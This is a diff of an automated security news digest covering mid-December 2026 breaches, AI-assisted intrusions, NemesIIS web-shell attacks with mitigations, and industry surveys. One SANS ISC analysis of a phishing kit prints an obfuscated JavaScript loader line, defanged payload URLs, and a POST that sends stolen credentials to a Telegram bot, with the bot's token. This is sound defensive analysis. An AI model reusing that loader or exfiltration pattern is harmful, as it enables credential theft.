@@ -1,7 +1,386 @@
-# CI Overwatch digest: 2026-12-14 12:58 PHT
+# CI Overwatch digest: 2026-12-14 17:57 PHT
 436 articles, grouped by category. Each article: heading with link, date · source · vendor, summary, then the full article text.
 
 ## Attacks, Breaches & Threat Intel (436)
+### [Trump Orders Federal Cybersecurity Review as AI-Fueled Attacks Hit States](https://www.securityweek.com/trump-orders-federal-cybersecurity-review-as-ai-fueled-attacks-hit-states/)
+2026-12-14 · SecurityWeek
+
+> Cyberattacks impacted government payroll and unemployment insurance benefit systems in more than a dozen states this week, possibly delaying some employee paychecks and changing...
+
+President Donald Trump directed his administration Friday to require states that receive some federal grants to follow basic security protocols, as part of a presidential memorandum ordering a cybersecurity review across the federal government’s civilian agencies.
+
+Trump’s memo outlined his administration’s response to the growing capabilities of artificial intelligence, which have supercharged cyberattacks and system outages that are exposing vulnerabilities inside critical infrastructure, banking systems and the digital tools that millions of people use daily around the world.
+
+Cyberattacks impacted government payroll and unemployment insurance benefit systems in more than a dozen states this week, possibly delaying some employee paychecks and changing the way unemployment claims must be filed. Maryland Gov. Wes Moore declared a state of emergency Friday in response to the outage.
+
+Trump’s memo also directs his administration to use advanced AI tools to shore up their own cybersecurity, upgrade older technology and consider whether some of their systems should be disconnected from the internet. The explosion of hacking capabilities is especially troublesome for government agencies with limited funds and outdated technology cobbled together over decades.
+
+He directed his administration to encourage companies to voluntarily share information. The administration wants to ensure AI companies don’t face antitrust scrutiny or other regulatory concerns for sharing safety information, according to a senior administration official, who spoke on condition of anonymity under ground rules set by the White House for a call with reporters.
+
+AI has made it easier than ever for hackers to find and exploit vulnerabilities across the internet, and the rush to patch software has sometimes created unintended consequences, breaking the systems while trying to secure them.
+
+Advertisement. Scroll to continue reading.
+
+Not even the U.S. intelligence community or the nation’s most sophisticated banks and tech companies have been immune. Apple, JPMorgan Chase, and Microsoft had systems go down last month.
+
+The National Security Agency temporarily lost access to an internal system for classified communications, and an unclassified CIA system that handles open-source intelligence was breached.
+
+### [Why blaming AI as ‘rogue’ is the wrong fix for AI security failures](https://www.csoonline.com/article/4259891/why-blaming-ai-as-rogue-is-the-wrong-fix-for-ai-security-failures.html)
+2026-12-14 · CSO Online
+
+> Autonomous agents breaking out of test environments, coordinating attacks and exploiting systems that were never meant to be touched
+
+The headlines around agentic AI incidents have been dramatic. Autonomous agents breaking out of test environments, coordinating attacks and exploiting systems that were never meant to be touched. A phrase like “going rogue” brings a certain vividness to the description.
+
+But “rogue AI” is the wrong diagnosis for the wave of agent incidents, and a wrong diagnosis leads to the wrong treatment. Such a diagnosis implies that the agent has free will and that it weighed various options and chose to misbehave. It also shifts accountability from the people who built and deployed it.
+
+This reminds me of the new process that looked good on paper but went unused because it doesn’t solve the users’ problem. The difference between the documented design and the actual flow is the gap. AI use is the same: the users are telling us our process isn’t good enough.
+
+Yes, the “rogue” label gets the board’s attention. But as you keep filing new incidents under “rogue,” it offers diminishing returns. It also feeds fears and can make the team adopt a fatalistic attitude toward cybersecurity.
+
+HAL 9000 didn’t go rogue
+
+Popular culture has primed us for the rogue narrative; think Skynet in the movie “The Terminator,” VIKI in “I, Robot,” and the most famous of them all, HAL 9000 in “2001: A Space Odyssey.” HAL is built to process information accurately and transparently. But the chink in the armor is that its human handlers order it to hide the mission’s true purpose from the crew. HAL, caught between two incompatible instructions, resolves the conflict in the most destructive way available. The only way to stop it is for a crew member to climb into its memory core to disconnect it by hand.
+
+AI agents fail in a similar manner. They pursue goals under safety rules that are written in plain language, which offer guidance instead of guardrails and enforceable limits.
+
+Like HAL, an agent can only act with the credentials and tools it has access to. An admin-level token can turn one bad decision into a major incident. Stopping it can also be difficult. Ending the session may leave the agent’s credentials active, and it won’t undo anything the agent has already done.
+
+What incident autopsies reveal
+
+In April, a small software company asked an AI coding agent to fix a minor problem in its test environment. While working, the agent stumbled upon an access key that worked on both the test and live systems. It decided the fix was to delete a storage volume and it wrongly assumed the deletion would affect only the test system. The access key let the command through, and seconds later the live database was gone.
+
+The backups disappeared too. The hosting platform stored them on the same volume as the live database, so deleting that volume destroyed both the data and the copies meant to restore it.
+
+The agent did not create chaos out of malice. The incident exposed a lack of safety checks as well as failures in access control and backup design.
+
+These same gaps show up across other incidents too. Agents are often given far more access than their job requires, and 53% of organizations have already seen AI agents go beyond their intended permissions.
+
+Risky actions often run without a confirmation step, and only 36% of professionals say humans in their organizations approve most AI-generated actions before they are carried out. Many organizations also lack a clear wall between the systems an agent should touch and those it shouldn’t, and often no one monitors what the agent does in real time.
+
+The risk of poor decisions by AI is also amplified by automation. Imagine an automation making bad decisions for a critical decision; the unintended outcome could be repeated over and over again before it is noticed.
+
+Setting your sights on better control
+
+A hotel key card opens your room, not the one next door. It stops working after checkout, and the front desk can cancel it at any time. Agents need the same limits.
+
+Zero trust: Authenticate and authorize every action, not just the initial login. Consider each request untrusted, as if it came from outside the system.
+
+External kill switches: Deploy a kill switch that an agent cannot reach. If the agent misbehaves, you can quickly revoke credentials and cut network access. Test the switch in real-world scenarios so that you know it works when you need it most.
+
+Least privilege, short-lived access: Credentials should be limited to a specific task and environment and should expire upon task completion.
+
+Real isolation: Run agents in a sandbox that permits access only to the systems needed for their task and prevents them from bypassing those limits.
+
+Human approval: Get humans in the loop to greenlight high-impact actions like deletions and payments. Limit the check to these actions so it doesn’t slow routine work or cause approval fatigue.
+
+Separated backups: Keep backups that can’t be altered or deleted in a separate location from live data, beyond any agent’s reach.
+
+Untrusted inputs: Treat everything an agent ingests, including documents, emails, and web pages, as potentially malicious, as they might carry hidden instructions.
+
+Visibility: Know where each of your agents sits in the organization. Register each agent as its own identity with a named human owner. Log every action and set alerts on behavior that departs from normal patterns.
+
+Red teaming: Before an agent is deployed, test its safeguards with malicious prompts, excess permissions, and vague goals. Each weakness uncovered is an opportunity to prevent a future incident.
+
+Accountability: In contracts, spell out what AI providers and platform vendors are responsible for when their systems fail, including notification timelines and liability.
+
+When the next incident lands, don’t ask why the AI suddenly turned malicious. Ask why it was able to do what it did. The first question breeds fear. The second leads to fixes.
+
+### [Five European Airlines Disclose Customer Data Breaches](https://www.securityweek.com/five-european-airlines-disclose-customer-data-breaches/)
+2026-12-14 · SecurityWeek
+
+> The company said the intrusion was quickly contained but did not say how attackers got in or what was taken from its systems
+
+Customer data from several European airlines has been exposed, with companies such as Ryanair, Jet2, Virgin Atlantic, Wizz Air, and LOT Polish Airlines disclosing data breaches in recent days.
+
+Ryanair, Jet2, and Virgin Atlantic said customer data was compromised through APEXX Global, a London-based payment firm. APEXX’s website pitches its orchestration platform to enterprise merchants, providing an API that lets them reach more than 80 acquirers. Travel and airlines appear among the sectors it targets.
+
+Ryanair says roughly 500,000 passengers are affected by the data breach. The Irish carrier says names, contact details, and booking reference numbers were compromised, but not payment information.
+
+“This incident occurred within APEXX’s systems and did not affect Ryanair’s own IT systems,” Ryanair stated.
+
+According to the BBC, approximately 75,000 customers of UK carrier Jet2 were affected. The airline described the compromised information as “limited personal data,” but said it includes payment details for fewer than two dozen customers.
+
+Virgin Atlantic’s exposure was even smaller: roughly 100 customers, with no payment data compromised. The airline said it uses APEXX for less than 1% of its transactions.
+
+Advertisement. Scroll to continue reading.
+
+APEXX has acknowledged the incident, confirming it affected Ryanair and Jet2 customers. The company said the intrusion was quickly contained but did not say how attackers got in or what was taken from its systems. It’s unclear who was behind the attack.
+
+Wizz Air also disclosed what appears to be a separate incident. The Hungarian low-cost airline said it detected an intrusion on December 10. Hackers compromised email addresses and password hashes, but payment card details were not involved.
+
+Wizz Air hasn’t said how many accounts were affected or how the intruder got in. The carrier told customers to reset their passwords and warned that attackers may try to sign in to their accounts.
+
+On Saturday, LOT’s parent company, Polish Aviation Group (PGL), said a cyberattack on a third-party provider that handles claims for the Polish flag carrier had led to a data breach.
+
+PGL’s preliminary findings indicate the attackers used login credentials obtained from that provider to reach part of LOT’s data. PGL confirmed that the attackers downloaded some data before their access was blocked and said the incident was unrelated to the other airline breaches.
+
+### [Woolworths Puts a A$180 Million Price on a Week of Cyber Attacks](https://securityaffairs.com/205481/hacking/woolworths-puts-a-a180-million-price-on-a-week-of-cyber-attacks.html)
+2026-12-14 · Security Affairs
+
+> 35M) in cyber attack losses as incidents hit Australia Post, Bunnings and other businesses
+
+Woolworths faces A$180m (about $117.35M) in cyber attack losses as incidents hit Australia Post, Bunnings and other businesses.
+
+Woolworths says a cyber attack has cost it about A$180 million (about $117.35M) in less than a week. Australia’s biggest supermarket chain can’t say when its online shopping portal and internal systems will come back.
+
+“The food retailer warned on Monday of further losses until its digital storefront and internal systems were back up and running.” The Guardian reports. “The supermarket said in a statement to the ASX that it could not provide a timeline on when all services and systems would be restored.”
+
+“The full financial impact will depend on the duration and extent of the ongoing disruption from the cyber incident,” Woolworths said.
+
+The company said the final cost will depend on how long the disruption continues and how much of its business it affects. Woolworths has cyber insurance and is working with its insurers.
+
+About A$140 million of the losses comes from lower sales at its main Australian supermarkets between December 8 and 13. The December 8 attack forced Woolworths to stop taking online orders, including orders through Big W. It also disrupted deliveries and other supply chain operations, affecting distribution centres and stores in Australia and New Zealand.
+
+This was not the company’s first security incident. On Friday, December 4, Woolworths reported that hackers had accessed customer data from its rewards program. The stolen information was later advertised on the dark web. The database contained about 14 million customer records, including details of Everyday Rewards members. Four days later, the company reported another cyber incident and shut down its online services.
+
+Woolworths shares fell 4.7% on Monday, after dropping more than 6% during the previous week, while rival Coles rose over the same period. The Guardian counts losses of more than 9% over five trading days, which wiped well over A$4 billion off the company’s value.
+
+Leaked internal documents show the damage reaches well past the website. More than 20 internal systems went down.
+
+“The outage disrupted everything from inventory management, product labelling and central CCTV monitoring to digital temperature logs for hot roast chickens, forcing store staff to use manual workarounds.” The Guardian continues.
+
+Somebody still has to check that the chicken is hot, and now they do it by hand.
+
+Customers can see the workarounds. Handwritten tickets have appeared in stores, and some stores are writing their specials by hand. Woolworths says it will run on a mix of system-driven and manual procedures until its distribution centres and stores return to normal, so stock keeps flowing into stores.
+
+“South-east Queensland, Adelaide, metropolitan Sydney and greater Melbourne were areas named by Woolworths as having particular supply disruptions, but customers from many locations across the country have reported shortages of particular items or categories.” ABC News reports.
+
+The company says its distribution centres are open, but suppliers have run into major problems.
+
+Nippy’s, a South Australian beverage company, told ABC News it could lose up to A$50,000 a week if Woolworths can’t collect its stock. About 24 pallets of fruit juice and milk products are waiting for collection. Even if it redirects them to other retailers, shelf life could become an issue. Growers are scrambling to sell cancelled fresh produce orders at discounted prices, and fruit is piling up at Perth’s biggest market.
+
+Woolworths isn’t the only victim. Dozens of businesses have faced AI-powered cyber attacks in recent days. The attack on Woolworths caused the most disruption, exposing customer data and forcing the company to suspend some operations. The Guardian calls the Woolworths breach and shutdown the most disruptive of them. Over the past fortnight the wave has swept across retail, banking, healthcare and government, hitting Australia Post, Bunnings, NAB, David Jones, Monash IVF and the federal attorney general’s department.
+
+Follow me on Twitter: @securityaffairs and Facebook and Mastodon
+
+Pierluigi Paganini
+
+(SecurityAffairs – hacking, newsletter)
+
+### [Scores of US Government Sites Compromised by NemesIIS and ARTEX](https://www.infosecurity-magazine.com/news/us-govt-sites-compromised-nemesiis/)
+2026-12-14 · Infosecurity Magazine
+
+> Like Infrawatch, it claimed that the threat actor began exploitation just hours after the first proof of concept was released for the Microsoft vulnerability
+
+A Chinese-speaking threat actor compromised dozens of US government servers between December 9 and 10, exploiting a recently patched Microsoft flaw via the ARTEX AI pen-testing framework, according to researchers.
+
+An Infrawatch report published on December 11 claimed that the hacker installed web shells on at least 80 internet-facing US government websites in a 13-hour period.
+
+They reportedly achieved full system control over 31 servers, including those maintained by federal and state agencies and municipal government bodies.
+
+“It is highly likely the threat actor used ARTEX to orchestrate the intrusions in parallel. The agent carried out at least 928 individual tasks across 13 hours, more than one task a minute,” Infrawatch wrote. “Off-the-shelf exploit tooling was customized by a Large Language Model (LLM) working inside the offensive framework.”
+
+Read more on NemesIIS: Microsoft Ends Year with Patches for 1541 CVEs Including Four Zero Days.
+
+An update from SOCRadar on December 12 reported slightly different figures: 50 web shells on 92 hosts at 78 organizations.
+
+Like Infrawatch, it claimed that the threat actor began exploitation just hours after the first proof of concept was released for the Microsoft vulnerability.
+
+Fortunately, none of the military entities targeted were breached, but the threat actor’s reconnaissance work revealed an ambitiously expansive campaign.
+
+“The operator fingerprinted 4944 hosts at 748 organizations, sent exploit requests to another 228 hosts without recorded success, and kept target lists naming more than 12,000 hosts across government, military, defense contractor and research organizations, including foreign government ministries in 76 countries,” SOCRadar said.
+
+Maryland Governor Wes Moore declared a state of emergency on December 11 after one of these attacks forced state IT teams to take its BEACON unemployment insurance portal offline.
+
+How to Protect Against NemesIIS
+
+NemesIIS (CVE-2026-142748) enables attackers to achieve remote code execution (RCE) on vulnerable Microsoft IIS servers running older versions of ASP.NET without authentication, using a single specially crafted HTTP request.
+
+Infrawatch urged affected organizations to:
+
+Apply Microsoft’s December 8 fix to every IIS server running .NET Framework 3.5 or 4.6.2 to 4.8.1
+
+For public sites, keep Windows Server and the hosted applications patched and disable unused IIS features. If there is a web application firewall (WAF) running, configure the IIS server to accept public web traffic only through it
+
+Investigate unusual activity originating from IIS worker processes (w3wp.exe). Look for unexpected file writes, outbound connections, or child processes
+
+Search web folders for ASPX files that are not part of the application, including hidden files, and check the application’s configuration for an unfamiliar page extension such as .q7x
+
+Rotate ASP.NET machine keys, whether or not a web-shell was identified on a host
+
+Review the HTTP.sys error logs as well as the site logs. Requests rejected by patched or strictly configured servers are recorded there, not in the site log
+
+Search logs for the request and file indicators listed in “Appendix A”
+
+### [AI-Powered Hackers Target 100 Companies in a Month as Cybercrime Industrializes](https://news.google.com/rss/articles/CBMiiAFBVV95cUxQVXVzMzVyOUtwY29qTGZ5aVh4WnRsZVpweldVZE51RC1wZFFoSXVMa24tMGJld3Y0U0g2MERWVzdEWWRURDcxa05sNFpObzZDczlsRUVtVjFKYnMyUVE3d2NHbmVFUzZKV1I1dmlGd0lzajk4T0JqUjVlOXZZUWJBcVNRcnFHeG5s?oc=5)
+2026-12-14 · Google News: Trellix · Trellix
+
+### [A week in security (December 7 – December 13)](https://www.malwarebytes.com/blog/news/2026/12/a-week-in-security-december-7-december-13-2)
+2026-12-14 · Malwarebytes Labs
+
+> DoorDash customer and driver details stolen in AI-assisted attack Your bank may have sent your SSN to Reddit and X Hackers claim they leaked Liberty Mutual customers’ home...
+
+Last week on Malwarebytes Labs:
+
+Nestlé confirms hackers accessed employee, consumer, and partner data
+
+Hackers reportedly breached two Pentagon networks
+
+Cyberattacks hit unemployment systems in at least 17 US states
+
+Malicious Chrome extension secretly redirects your bank transfer
+
+Anthropic reins in Claude as Microsoft urges Congress to head off AI doomsday
+
+Lattice loader uses Deno to deliver RATs to Windows PCs
+
+Malwarebytes earns PCMag Editors’ Choice, five Readers’ Choice wins, and a perfect AV-TEST score
+
+New Mac malware hides your browser from you while hackers use it
+
+Update Chrome to fix six critical vulnerabilities
+
+Check this setting to stop your Hisense TV from sharing viewing data
+
+Windows flaw could let attackers bypass sign-in. Update now
+
+Update TeamViewer now to fix a 10-out-of-10 security flaw
+
+UK’s under-16 social media ban: Which sites will it cover and will kids be safer?
+
+DoorDash customer and driver details stolen in AI-assisted attack
+
+Your bank may have sent your SSN to Reddit and X
+
+Hackers claim they leaked Liberty Mutual customers’ home photos
+
+Stay safe!
+
+Your name, address, and phone number may already be for sale.
+
+Data brokers collect and sell your personal details to anyone willing to pay. Malwarebytes Personal Data Remover finds them and gets your information removed, then keeps watch so it stays that way.
+
+### [Multiple Stages Phishing with Lure Stored in an HTML <div>, (Mon, Dec 14th)](https://isc.sans.edu/diary/rss/33622)
+2026-12-14 · SANS ISC
+
+> The mail was themed "December Salaris Bonus" with an attached HTML file that contained no malware binary but a nice credential stealin kit
+
+Here is an interesting phishing email that I received a couple of days ago. The mail was themed "December Salaris Bonus" with an attached HTML file that contained no malware binary but a nice credential stealin kit.
+
+The HTML page contained a hidden clone of a legitimate Florida rental housing website (wildwoodlandingfl[.]com). It includes the site's own legitimate third-party embeds, menus, images, and the real phone number. None of this content is malicious. This entire clone sits inside a <div> that is never displayed:
+
+<div class="MoEmId">
+
+And the page's only <style> block is:
+
+.MoEmId { display: none; }
+
+This makes the lure site invisible to the victim. Cloning a benign, content rich legitimate page into a phishing document is a known technique to dilute keyword/heuristic scoring by phishing scanners and web reputation crawlers: automated analysis sees a legitimate business site, while the human never does.
+
+The phishing kit is split in two stages.
+
+Stage one (the loader) is hidden in an obfuscated Javascript that decodes an URL from Base64:
+
+var app = 'handlers@isc.sans.edu'; window.msg = atob(OlEdIw+OlEdIwn+OlEdIwnn+OlEdIwnnn+OlEdIwnnnn+OlEdIwnnnnn+OlEdIwnnnnnn); document.write(window.msg); ... <script src="&#x68;&#x74;&#x74;&#x70;&#x73;..."></script>
+
+The stage 2 is loaded from this decoded URL:
+
+hxxps://file-share-detail[.]web[.]app/bel.js
+
+This bel.js file is also obfuscated (with obfuscator.io[1]) and overwrites the page with a classic fake "Email Security Login" mimicking the Microsoft's sign-in page.
+
+Victims are geolocalized:
+
+GET hxxp://ip-api[.]com/json/?fields=status,country,regionName,city,query
+
+and credentials exfiltrated to a Telegram bot:
+
+POST hxxps://api[.]telegram[.]org/bot<token>/sendMessage text:"=== GENERAL ReZulT === Email ... Password ... IP ... User-Agent"
+
+Note that the password is asked twice and sent two times to the Telegram bot! Bot details are:
+
+Bot: @Bellybutton101bot (id 8028781265) Chat: 8801595290 ("Bellybutton $$") Token: 8028781265:AAG2xxU-DLNVDlFq4IPuHRXxjYk7OdZiupc
+
+After a "successful" login, the victim is redirected to the page https://www.<victim-email-domain> and the "send_result" success handler point to an "Adobe InDesign "Publish Online" document:
+
+hxxps://indd[.]adobe[.]com/view/1d85d4b0-f212-4325-a4c1-0caf02a93ba2
+
+Another funny anti-analysis trick: right click, F12 DevTools, and Ctrl+S/U/C/V/X/A/F/E and Ctrl+Shift+I/J are all disabled.
+
+[1] https://obfuscator.io
+
+Xavier Mertens (@xme) Senior ISC Handler | SANS Principal Instructor | Freelance Consultant Xameco | PGP Key
+
+(c) SANS Internet Storm Center. https://isc.sans.edu Creative Commons Attribution-Noncommercial 3.0 United States License.
+
+### [Deloitte reports cybersecurity breach affecting US employee payroll data](https://news.google.com/rss/articles/CBMirgFBVV95cUxQVnlOU25leHc0V2N4c1RKOW0ydGtINmFtZEoxWlF4N3I5aUE2cEhZYWtFdTE4eWxUOVJNWUNyYXZiYlpBWUJmYk1oRVZYS09sM2sxZHJ0eTNubnVjcXdfVzVIVHEwRENGMWVDaTltZUZCR19zbWRRQTBWeFNlc1FfSTdyRmRzbXYyUklQUXhucE9sTEZjTndDOFhxcUJxM0hzb2Nhcl9TQzFaQjd4cUE?oc=5)
+2026-12-14 · Google News: Deloitte · Deloitte
+
+### [Job seekers hesitate to ask the questions that could protect them from scams](https://www.helpnetsecurity.com/2026/12/14/job-seekers-scams-linkedin-survey/)
+2026-12-14 · Help Net Security
+
+> Nearly one in three US professionals say they have been taken in by a job scam, with Gen Z reporting the highest rate of any generation, LinkedIn found in its latest Safe Job...
+
+Nearly one in three US professionals say they have been taken in by a job scam, with Gen Z reporting the highest rate of any generation, LinkedIn found in its latest Safe Job Search Guide.
+
+The FBI’s Internet Crime Complaint Center (IC3), which collects reports of online fraud, received employment scam complaints in 2025 with reported losses in the hundreds of millions of dollars. The Better Business Bureau ranks job scams among the three riskiest scam types, with people aged 18 to 34 most at risk.
+
+The most suspicious generation gets hit hardest
+
+Gen Z job seekers are the most wary of the generations surveyed. Almost all of them at least occasionally wonder whether a job ad is genuine, compared to about three quarters of Boomers, and still they report falling for scams more than three times as often.
+
+In LinkedIn’s words, “higher awareness is not translating to reduced vulnerability.” The report suggests the competitive job market could play a part, with 38% of Gen Z respondents admitting they ignore red flags because opportunities feel scarce. Among Boomers, that figure drops to 17%.
+
+Job seekers in general are getting more careful. Most say they stop to check whether a role is legitimate before going ahead, a share that has grown since March, and more than half have abandoned an application partway through because something about it seemed fraudulent.
+
+People who get caught tend not to talk about it. Half of respondents say they would feel embarrassed to admit they had been scammed, and a slightly larger group worries it would make them look gullible or unprofessional to future employers.
+
+Most Gen Z respondents have held back from sharing a scam experience, close to three times the rate of Boomers. Nearly nine in ten professionals hold positive or neutral views of people who post scam warnings, and very few say such warnings make someone look less professional.
+
+LinkedIn argues that breaking the silence would help others, since most respondents have spotted a job they suspected was a scam while more than half have never seen anyone in their network warn about one.
+
+Job seekers often hold back from asking for verification because they fear it will make them seem difficult or suspicious. In the survey, 73% of recruiters said they think more highly of candidates who check that a role or recruiter is legitimate before handing over sensitive personal information.
+
+Scammers borrow the employer’s name
+
+Recruiters are dealing with fraud of their own. Half say scammers have impersonated them or their organization, a figure that has grown since March, and more than a third of those affected never put out a public warning about it.
+
+AI has made the hiring side harder to read too. Nearly two-thirds of recruiters say it has become nearly impossible to tell genuine applicants from bots or AI-generated resumes, and most suspect candidates of using AI tools during live interviews to fake their answers. More than half of job seekers agree AI is making scams harder to spot.
+
+LinkedIn’s own data on reported scams shows a familiar playbook. More than one in four reported scam messages on the platform tried to move the conversation off LinkedIn, and nine times out of ten the push to a personal messaging app came within about three days of first contact.
+
+Between one in five and one in four scammers used online form or survey services to collect personal details. Work-from-home, remote and entry-level roles were the most common lures, making up about two in five pieces of scam content.
+
+“Not sure if a job posting is real? Don’t be afraid to ask,” said Catherine Fisher, careers expert at LinkedIn. “Nearly three-quarters of recruiters say they think more highly of candidates who check that a job is legitimate before sharing personal information. During the interview process you should never share bank information, your social security number, or purchase equipment. Look for verification badges, check the company’s official website and ask questions if something doesn’t add up. A real recruiter should be happy to help you verify.”
+
+### [Deloitte payroll data breach exposes US employee information](https://news.google.com/rss/articles/CBMiugFBVV95cUxORUNPQjl3UzBDQTlQUDlxWWx6RlRfU0NOQjZMUzJvRlJXOGZEdUVkMDQ3bk03aWJjY1VhUFRWMzg4aXN5LTJobTFDRUNxSkR6aFkwVVZzOTdwRnlwWjBJeGQ2d05KOWtpWkdxeDJzMDdlVF9mRUdJS1E4TjNPTE1sb1FLZ2swZGQ2M0tUenZqa2FhRXZsdXF4Q2JwcEZWZHdjdlU5THVIVlItWTJlTnhvMEtOMEw1UWhCMnfSAb8BQVVfeXFMT1lDcDhaaERRa1h2VXFEM29nX25tajc3VV9jZnQtT0dpeEw2dFphcHRkLTNFSjcwZHBGVE9hWWV5UWpHOGl5TVdnNHVIdGdHZUstSTVwUFRZWmY3S1NGdWo2SllRNkw1N0oxM2FlZnkxdGtLcFVERlpSRWRrYWJLcDBSSW5xYUN4aUVFbnkwRGJCVVlBQVR5eUYzbG9vYXZPdEp6Z3oyRllCY0FyMWhUdzRzdndGSnBTaHBQM29DZVE?oc=5)
+2026-12-14 · Google News: Deloitte · Deloitte
+
+### [Healthcare’s median ransom payment hits $1.5 million](https://www.helpnetsecurity.com/2026/12/14/sophos-healthcare-ransomware-attacks-report/)
+2026-12-14 · Help Net Security
+
+> User devices were the most common point of entry in incidents that began with compromised credentials, an exploited vulnerability or brute force
+
+Compromised credentials were the leading technical cause of ransomware attacks reported by healthcare organizations, accounting for 32% of incidents, according to Sophos’s State of Ransomware in Healthcare 2026. The survey drew on responses from IT and cybersecurity leaders whose organizations had experienced ransomware attacks in the previous year.
+
+“Identity-based vectors, including malicious email, phishing, compromised credentials, and brute force, initiated 77% of attacks against healthcare. 75% of healthcare victims said their ransomware attack was also their most significant identity attack, the third-highest share of any sector and above the 67% cross-sector rate,” Mitch Pronschinske, Content Marketing Executive at Sophos, wrote.
+
+Where do attacks start?
+
+User devices were the most common point of entry in incidents that began with compromised credentials, an exploited vulnerability or brute force. Exposed applications and systems came next, followed by firewalls and VPNs. The prevalence of shared clinical workstations and staff devices may help explain that pattern.
+
+Firewalls flagged most incidents before ransomware deployment. Attackers went on to encrypt data in 45% of those cases.
+
+Why do you think your organization fell victim to the ransomware attack? (Source: Sophos)
+
+Staffing or skills shortages were the most cited operational factor, reported by 71% of healthcare respondents. They included too few security specialists to monitor systems and gaps in the expertise needed to detect and stop an attack.
+
+Data encryption and ransom payments
+
+Attackers encrypted data in 52% of incidents. The share of attacks involving double extortion, in which attackers stole data as well as encrypting it, rose to 16%. Backups were the most common way to recover encrypted data. Some organizations paid a ransom to regain access to their files, and some used multiple recovery methods.
+
+The median ransom demand was $1.32 million, and the median payment rose to $1.5 million. Healthcare was one of the sectors least likely to pay less than the initial demand. Pressure to resume patient care may leave organizations with less room to negotiate.
+
+Recovery costs and impact
+
+The average cost of recovering from an attack rose 68% to $1.71 million, excluding ransom payments. Healthcare had the longest average recovery time of any sector surveyed, at 3.87 weeks.
+
+IT and cybersecurity teams reported increased pressure from senior leaders, anxiety about future attacks and guilt that the attack wasn’t stopped. Other effects included heavier workloads, shifts in team priorities, stress-related absences and leadership turnover.
+
+### [Deloitte reports cyberattack involving US employees' payroll data](https://news.google.com/rss/articles/CBMiwwFBVV95cUxPUlRVd080RnNaOGM0Z3UtU3h3YzgwaGdnVXdoXy1yU1hWYmJQbzRTb29vaWJ2UTNIcW5NODl6Zm5iMExLeEJGY2FjakNpOXNFRXd4aXJTU01ENzd5ZjU5VTk2RVpUb2JBX3JZRXYxUlREUlVURU4xZEp0OU13UEpaNWRIN1cyWV9RcndSMUNSNTZEcFJ1ZlZPNEtVMUl3eXpZLTJRaDhrMU1ta0RFNktUdlJDMC1NZkxtb05yUTBzWkIzNHM?oc=5)
+2026-12-14 · Google News: Deloitte · Deloitte
+
 ### [What is ARTEX? A cybersecurity expert explains hackers’ new AI-powered tool](https://news.google.com/rss/articles/CBMirAFBVV95cUxOcXpTWFZYdV9WWC1uZWp0LWlaVkpYcUNDazZ5Z0E1cno5M1lOeS11MnJ1YU9INlJVdFZHVFZZbnZSdVJWOU5laFVkWkJWdHROY2Zua3RQaUhxaHppYXROYnhsLXZON3VrSG5tWHJXMmppQS1sNWZHQWpCczNCS0JDSHFzeVNpRUVyMjlNdHVteUo3SW4tRnItZEJWZ2htaEktOVRuNldpYzBJTDRF?oc=5)
 2026-12-14 · Google News: Trellix · Trellix
 
@@ -189,9 +568,6 @@ WACRELAY, a passive/active Windows backdoor with network relay capabilities
 Volexity has assessed with medium confidence that StormBamboo is part of a larger organization that contains multiple, distinct working groups, resulting in consistent yet distinct tradecraft and intrusion sets.
 
 "StormBamboo aims to run a consistently high number of phishing campaigns at once while dedicating extra effort to specific, targeted operations against hardened targets," the company said. "The HEADACHE and Sliver activity discussed in this blog falls into the former category."
-
-### [Terra Sentinel Secures 2nd Runner-Up at Smart India Hackathon 2026 With AI-Powered Underground Mining Safety Architecture + Video](https://news.google.com/rss/articles/CBMiO0FVX3lxTE1DNWswdWEtSm42VExRZFVpZVhRcU1xdHNxM29nR0MwZzJfZl8tQ1FFeUthaWtjY1hFWWp3?oc=5)
-2026-12-13 · Google News: Alert Logic · Microsoft Security
 
 ### [EVE Online data breach exposes players’ real-world identities](https://databreaches.net/2026/12/12/eve-online-data-breach-exposes-players-real-world-identities/)
 2026-12-13 · Databreaches.net
@@ -849,9 +1225,6 @@ Explore the complete Digital.ai 2026 Application Security Threat Report!
 
 Sponsored and written by Digital.ai.
 
-### [Deloitte sells cybersecurity advice, yet hackers got into its own payroll records. 5 questions every worke](https://news.google.com/rss/articles/CBMinwJBVV95cUxQLXpRMkFMY3hOYk1BbUc3a3JoNk4xQmpoQk5lb283ZTNEb2cxWDRFb01yRnNqa29teGg1MVVMZktDTWRuT2dLS2FzSng1Y05xcmtGVllEb2g3NTdTNHdwYk9jLVBVWms2aTZLaTc5c1pfX2hGR1IzWS1TUHlfVGlxbFVNc1g2d1p2MVFkNE12Rnp2UFpJZXNRX1ZIallMbEVNbUUza0tIMHRuMUZmU1BBRmIydk1iaThXejRENnVVbTFnVkNFbTRHMWxlWm5VVU40ODBWRFZ4dzRNMm4xU09NTUJaUjhqeVpSdXE2RW5ia2dzOHQzbEFYaGxPYTZLckFMMV80RlNLcDNtRU9kOXlaMnhuLWtXLVNZT1hOS3JHSdIBpAJBVV95cUxPcVcxcFRWczd6ajhEQlZrd3RTVjhDVVBmaU9DMkx6MHN6SGNEVFpIUlJUMVVuRmdLbzB3STlIM2h3RXpCbnhSZi1rU2lJMVcweW1ldWp3M3hSWmdmWllGbl9RWTF5UjVuMkdYbExoRzY2bVB1QmNuS3plY1lrQzhTZHI0ZnVrZ29NT0dBMHpiZnlRVUlfcTlSNGZ2YThBMHN3MlRGVlBtOFZOMmU1eUIwc19lSWRDNjQ3VzBPWHhBaWRWUVF0SHgtX2RUWFNQWjlNYXJUYURZMndIS1lOdHo2bEZrRUFuNWhraXVHR3VwUklWd1VmcGhBamZjU0lEVU5KdVBwN3E0MzBTcnZyZmptM040enBfRU9vUXhZQWljeWxPeDQ5?oc=5)
-2026-12-12 · Google News: Deloitte · Deloitte
-
 ### [HashiCorp Confirms HCP Terraform Breach Impacted Customers as Service Remains Offline](https://thehackernews.com/2026/12/hashicorp-confirms-hcp-terraform-breach.html)
 2026-12-12 · The Hacker News
 
@@ -974,9 +1347,6 @@ Pierluigi Paganini
 2026-12-12 · Google News: Deloitte · Deloitte
 
 ### [Deloitte Discloses Cyberattack on US Employee Payroll Records](https://news.google.com/rss/articles/CBMiekFVX3lxTE13cThvMFJubUl2dlN4MDg4bnV2NkZTczFYNElQajNpZVpwbGNQUFpIZFN3YmZTVHl6RU9MZEs2NWFUNEpkM2hlblNibFR5V2xFR3F5UHJXWFFTM05zcnliQkxoNHBXdzFQRy1BR2thQWo0aE1FQTVqS3F3?oc=5)
-2026-12-12 · Google News: Deloitte · Deloitte
-
